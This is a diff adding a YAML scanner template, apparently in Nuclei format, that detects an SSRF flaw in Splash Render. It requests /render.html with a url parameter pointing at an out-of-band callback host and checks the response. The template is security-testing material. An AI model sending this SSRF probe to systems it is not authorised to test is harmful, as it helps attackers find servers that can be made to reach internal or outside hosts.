@@ -1,0 +1,31 @@
+id: splash-render-ssrf
+name: Splash Render - SSRF
+author: pwnhxl
+severity: high
+description: Splash Render is vulnerable to Server-Side Request Forgery (SSRF) Vulnerability.
+tags:
+- splash
+- ssrf
+- oast
+- oss
+- vuln
+- nuclei
+references:
+- https://github.com/scrapinghub/splash
+- https://b1ngz.github.io/splash-ssrf-to-get-server-root-privilege/
+info:
+  cwe-id: CWE-99
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /render.html?url=https://oast.live
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - Interactsh Server
+  - type: status
+    status:
+    - 200
